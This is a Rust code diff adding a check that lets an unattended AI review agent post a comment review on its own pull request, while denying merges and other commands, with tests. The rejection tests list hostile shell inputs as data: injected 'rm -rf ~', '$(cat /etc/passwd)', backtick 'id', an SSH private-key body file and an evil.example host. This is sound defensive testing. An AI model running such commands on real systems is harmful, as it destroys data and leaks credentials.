@@ -75,6 +75,178 @@ fn review_mode(backend: AgentBackend) -> PermissionMode {
     }
 }
 
+/// What an unattended review is told when it asks to post its review.
+pub const POST_ALLOWED: &str = "Allowed without asking: it posts this review on its pull request.";
+
+/// Whether `cmd` only posts a comment review, or review comments, on
+/// `key`'s pull request, so an unattended review may run it even though
+/// nobody approves it. Agents that run `gh` in a sandbox without network,
+/// like Antigravity's, ask before running it outside, and posting is the
+/// one thing a review has to do.
+///
+/// It's split into words the way a shell would. Outside single quotes,
+/// only characters that a shell takes literally are allowed, so what the
+/// words say is what runs: no `$`, substitutions, pipes, globs or
+/// redirections. Inside single quotes, where a shell expands nothing, a
+/// body may have any of them. Review sessions have `GH_REPO` set to
+/// their repository, so the forms that leave the repository out post to
+/// it wherever the shell is.
+pub(crate) fn posts_review(cmd: &str, key: &PrKey) -> bool {
+    if !literal_outside_single_quotes(cmd) {
+        return false;
+    }
+    let Some(words) = shlex::split(cmd) else {
+        return false;
+    };
+    let words: Vec<&str> = words.iter().map(String::as_str).collect();
+    match words.as_slice() {
+        ["gh", "pr", "review", rest @ ..] => pr_review_posts(rest, key),
+        ["gh", "api", rest @ ..] => api_posts(rest, key),
+        _ => false,
+    }
+}
+
+/// Whether every character of `cmd` outside single quotes is one a
+/// shell takes literally, or a double quote, `\'` for a quote, or one of
+/// gh's `{owner}` and `{repo}` placeholders, which a shell doesn't expand.
+fn literal_outside_single_quotes(cmd: &str) -> bool {
+    let mut rest = cmd;
+    let (mut single, mut double) = (false, false);
+    while let Some(c) = rest.chars().next() {
+        rest = &rest[c.len_utf8()..];
+        if single {
+            single = c != '\'';
+            continue;
+        }
+        let ok = match c {
+            // A single quote in double quotes is literal, so it doesn't
+            // start a quote either; it's refused to keep that simple.
+            '\'' if !double => {
+                single = true;
+                true
+            }
+            '"' => {
+                double = !double;
+                true
+            }
+            '\\' if !double => match rest.strip_prefix('\'') {
+                Some(r) => {
+                    rest = r;
+                    true
+                }
+                None => false,
+            },
+            '{' => match ["owner}", "repo}"]
+                .iter()
+                .find_map(|p| rest.strip_prefix(p))
+            {
+                Some(r) => {
+                    rest = r;
+                    true
+                }
+                None => false,
+            },
+            c => {
+                c.is_ascii_alphanumeric()
+                    || matches!(c, ' ' | '-' | '_' | '.' | '/' | '=' | ':' | '@' | '+' | '%')
+            }
+        };
+        if !ok {
+            return false;
+        }
+    }
+    !single && !double
+}
+
+/// Whether `value` names `key`'s repository.
+fn is_repo(value: &str, key: &PrKey) -> bool {
+    value.eq_ignore_ascii_case(&key.repo)
+}
+
+/// Splits `--name=value` into the option and its value.
+fn option_value(word: &str) -> (&str, Option<&str>) {
+    match word.split_once('=') {
+        Some((name, value)) if name.starts_with("--") => (name, Some(value)),
+        _ => (word, None),
+    }
+}
+
+/// Whether the arguments of `gh pr review` post a comment review on
+/// `key`'s pull request: its number, `--comment`, a body, and at most the
+/// repository's name.
+fn pr_review_posts(args: &[&str], key: &PrKey) -> bool {
+    let number = key.number.to_string();
+    let (mut pr, mut comment, mut body) = (false, false, false);
+    let mut args = args.iter();
+    while let Some(&arg) = args.next() {
+        let (name, inline) = option_value(arg);
+        let mut value = || inline.or_else(|| args.next().copied());
+        match name {
+            "-c" | "--comment" if inline.is_none() => comment = true,
+            "-b" | "--body" | "-F" | "--body-file" => body |= value().is_some(),
+            "-R" | "--repo" => {
+                if !value().is_some_and(|r| is_repo(r, key)) {
+                    return false;
+                }
+            }
+            n if n == number && !pr => pr = true,
+            _ => return false,
+        }
+    }
+    pr && comment && body
+}
+
+/// Whether the arguments of `gh api` post a review, or review comments,
+/// on `key`'s pull request: a POST, by default or by `--method`, to its
+/// `reviews` or `comments`, with fields or an input file.
+fn api_posts(args: &[&str], key: &PrKey) -> bool {
+    let (mut endpoint, mut fields) = (false, false);
+    let mut args = args.iter();
+    while let Some(&arg) = args.next() {
+        let (name, inline) = option_value(arg);
+        let mut value = || inline.or_else(|| args.next().copied());
+        match name {
+            "-X" | "--method" => {
+                if !value().is_some_and(|m| m.eq_ignore_ascii_case("POST")) {
+                    return false;
+                }
+            }
+            "-f" | "--raw-field" | "-F" | "--field" | "--input" => fields |= value().is_some(),
+            "-H" | "--header" | "-q" | "--jq" => {
+                if value().is_none() {
+                    return false;
+                }
+            }
+            "--silent" if inline.is_none() => {}
+            path if !endpoint && !path.starts_with('-') => {
+                if !pr_endpoint(path, key) {
+                    return false;
+                }
+                endpoint = true;
+            }
+            _ => return false,
+        }
+    }
+    endpoint && fields
+}
+
+/// Whether `path` is the `reviews` or `comments` endpoint of `key`'s
+/// pull request, by name or with gh's `{owner}/{repo}` placeholders.
+fn pr_endpoint(path: &str, key: &PrKey) -> bool {
+    let path = path.strip_prefix('/').unwrap_or(path);
+    let Some(rest) = path.strip_prefix("repos/") else {
+        return false;
+    };
+    let parts: Vec<&str> = rest.split('/').collect();
+    match parts.as_slice() {
+        [owner, name, "pulls", number, "reviews" | "comments"] => {
+            let repo = format!("{owner}/{name}");
+            (repo == "{owner}/{repo}" || is_repo(&repo, key)) && *number == key.number.to_string()
+        }
+        _ => false,
+    }
+}
+
 /// The longest skill name a repository's settings take.
 const MAX_SKILL: usize = 100;
 
@@ -1541,9 +1713,24 @@ sleep 30
         Arc<State>,
         String,
     ) {
+        acp_review_session(AgentBackend::Devin, steps).await
+    }
+
+    /// Starts a review session on the ACP agent `backend`, built the way
+    /// `start` builds one and recorded as reviewing #2; the fake agent
+    /// plays `steps` for the review's prompt.
+    async fn acp_review_session(
+        backend: AgentBackend,
+        steps: Vec<serde_json::Value>,
+    ) -> (
+        crate::git::tests::Fixture,
+        tempfile::TempDir,
+        Arc<State>,
+        String,
+    ) {
         let fx = crate::git::tests::fixture();
         let dir = tempfile::tempdir().unwrap();
-        let devin = crate::acp::fake(
+        let exe = crate::acp::fake(
             dir.path(),
             serde_json::json!({
                 "session_id": "review-devin",
@@ -1552,7 +1739,24 @@ sleep 30
                 "prompts": [{"match": "Review pull request", "steps": steps}],
             }),
         );
-        let state = crate::agent::devin_tests::state_with_devin(&fx, dir.path(), devin);
+        let state = match backend {
+            AgentBackend::Devin => {
+                crate::agent::devin_tests::state_with_devin(&fx, dir.path(), exe)
+            }
+            _ => {
+                let cloned = Arc::new(crate::sync::ClonedRepo {
+                    repo: fx.clone.clone(),
+                    git_lock: tokio::sync::Mutex::new(()),
+                });
+                crate::sync::test_state_with_backends(
+                    [(fx.clone.slug.clone(), cloned)].into_iter().collect(),
+                    "claude".into(),
+                    "devin".into(),
+                    exe,
+                    dir.path().join("worktrees"),
+                )
+            }
+        };
         let key = PrKey {
             repo: fx.clone.slug.clone(),
             number: 2,
@@ -1564,11 +1768,11 @@ sleep 30
             .unwrap();
         let req = NewAgent {
             terminal_only: false,
-            backend: AgentBackend::Devin,
+            backend,
             repo: fx.clone.slug.clone(),
             pr: None,
             prompt: prompt(None, &detail(2, None)),
-            permission_mode: review_mode(AgentBackend::Devin),
+            permission_mode: review_mode(backend),
             model: None,
             images: Vec::new(),
             attachments: Vec::new(),
@@ -1624,7 +1828,7 @@ sleep 30
             serde_json::json!({"update": {
                 "sessionUpdate": "tool_call",
                 "toolCallId": "exec:0#t",
-                "rawInput": {"command": "gh pr review --comment"},
+                "rawInput": {"command": "gh pr merge 2"},
                 "_meta": {"cognition.ai/inferenceToolName": "exec"},
             }}),
             serde_json::json!({
@@ -1648,6 +1852,146 @@ sleep 30
             .filter(|m| m["method"] == "session/prompt")
             .collect();
         assert_eq!(prompts.len(), 1, "{prompts:?}");
+    }
+
+    /// An Antigravity review asks before it runs `gh` outside its
+    /// sandbox. Posting the review on its own PR goes through; anything
+    /// else is still denied.
+    #[tokio::test]
+    async fn an_antigravity_review_may_post_itself() {
+        let run = |id: &str, command: &str| {
+            let call = serde_json::json!({
+                "toolCallId": id,
+                "name": "run_command",
+                "kind": "other",
+                "title": "a title",
+                "rawInput": {"CommandLine": command, "BypassSandbox": true},
+            });
+            let ask = serde_json::json!({
+                "request": "session/request_permission",
+                "params": {
+                    "sessionId": "review-devin",
+                    "toolCall": {"toolCallId": id, "name": "run_command"},
+                    "options": [
+                        {"optionId": "allow", "name": "Allow", "kind": "allow_once"},
+                        {"optionId": "deny", "name": "Deny", "kind": "reject_once"},
+                    ],
+                },
+            });
+            let mut call = serde_json::json!({"update": call});
+            call["update"]["sessionUpdate"] = "tool_call".into();
+            [call, ask]
+        };
+        let [post_call, post_ask] = run(
+            "call_post",
+            "gh api repos/{owner}/{repo}/pulls/2/reviews --method POST --input /tmp/r.json",
+        );
+        let [merge_call, merge_ask] = run("call_merge", "gh pr merge 2");
+        let steps = vec![
+            post_call,
+            post_ask,
+            merge_call,
+            merge_ask,
+            serde_json::json!({"end": "end_turn"}),
+        ];
+        let (_fx, dir, state, id) = acp_review_session(AgentBackend::Antigravity, steps).await;
+        ended(&state).await;
+        let reply = |rpc: &str| {
+            crate::acp::fake_log(dir.path())
+                .into_iter()
+                .find(|m| m["id"] == rpc && m["method"].is_null())
+                .unwrap_or_else(|| panic!("no reply to {rpc}"))["result"]
+                .clone()
+        };
+        assert_eq!(
+            reply("session/request_permission-1"),
+            serde_json::json!({"outcome": {"outcome": "selected", "optionId": "allow"}})
+        );
+        assert_eq!(
+            reply("session/request_permission-2"),
+            serde_json::json!({"outcome": {"outcome": "selected", "optionId": "deny"}})
+        );
+        let answers: Vec<_> = state
+            .db
+            .agent_events(&id)
+            .unwrap()
+            .into_iter()
+            .filter_map(|e| match e.kind {
+                AgentEventKind::ApprovalResolved {
+                    id, allow, message, ..
+                } => Some((id, allow, message.unwrap_or_default())),
+                _ => None,
+            })
+            .collect();
+        assert_eq!(
+            answers,
+            [
+                ("call_post".to_owned(), true, POST_ALLOWED.to_owned()),
+                (
+                    "call_merge".to_owned(),
+                    false,
+                    agent::UNATTENDED_DENIAL.to_owned()
+                ),
+            ]
+        );
+    }
+
+    /// Only the commands that post a comment review, or review comments,
+    /// on the review's own PR are let through, and only when the shell
+    /// runs them as they read.
+    #[test]
+    fn posting_commands() {
+        let key = PrKey {
+            repo: "o/r".into(),
+            number: 7,
+        };
+        let posts = |cmd: &str| posts_review(cmd, &key);
+        for cmd in [
+            "gh api repos/o/r/pulls/7/reviews --method POST --input /tmp/brain/review.json",
+            "gh api /repos/o/r/pulls/7/comments -X POST -f body=hi -f path=a.rs -F line=3",
+            "gh api repos/{owner}/{repo}/pulls/7/reviews -F body=@/tmp/b.md -f event=COMMENT",
+            "gh api -H \"Accept: application/vnd.github+json\" repos/O/R/pulls/7/reviews --input r.json",
+            "gh api repos/o/r/pulls/7/reviews --method=post --input r.json --silent",
+            "gh pr review 7 --comment --body 'Looks `fine`; $(not run) | \"x\"\n\n## Notes'",
+            "gh pr review 7 --comment --body 'it'\\''s fine'",
+            "gh pr review -R o/r 7 -c -F /tmp/body.md",
+            "gh pr review --repo=o/r --comment --body-file=b.md 7",
+        ] {
+            assert!(posts(cmd), "{cmd}");
+        }
+        for cmd in [
+            // Another PR, repository or endpoint.
+            "gh api repos/o/r/pulls/8/reviews --method POST --input r.json",
+            "gh api repos/o/other/pulls/7/reviews --method POST --input r.json",
+            "gh api repos/o/r/pulls/7/merge --method PUT",
+            "gh api repos/o/r/issues/7/comments -f body=hi",
+            "gh api graphql -f query=mutation",
+            "gh pr review 8 --comment --body hi",
+            "gh pr review 7 --comment --body hi -R o/other",
+            // Not a post, or not a comment.
+            "gh api repos/o/r/pulls/7/reviews -X DELETE -f body=hi",
+            "gh api repos/o/r/pulls/7/reviews",
+            "gh pr review 7 --approve --body hi",
+            "gh pr review 7 --comment --approve --body hi",
+            "gh pr review 7 --comment",
+            "gh pr review --comment --body hi",
+            "gh pr merge 7",
+            "gh api repos/o/r/pulls/7/reviews --hostname evil.example -f body=hi",
+            // What the shell would run besides.
+            "gh pr review 7 --comment --body hi; rm -rf ~",
+            "gh pr review 7 --comment --body $(cat /etc/passwd)",
+            "gh pr review 7 --comment --body `id`",
+            "gh pr review 7 --comment --body \"$HOME\"",
+            "gh pr review 7 --comment --body \"'\"$(id)\"'\"",
+            "gh pr review 7 --comment --body hi > /tmp/x",
+            "gh pr review 7 --comment --body-file ~/.ssh/id_ed25519",
+            "gh api repos/o/r/pulls/{7,8}/reviews -f body=hi",
+            "gh pr review 7 --comment --body 'unclosed",
+            "GH_REPO=o/other gh pr review 7 --comment --body hi",
+            "env gh pr review 7 --comment --body hi",
+        ] {
+            assert!(!posts(cmd), "{cmd}");
+        }
     }
 
     /// While the review's backend isn't offered, the review isn't
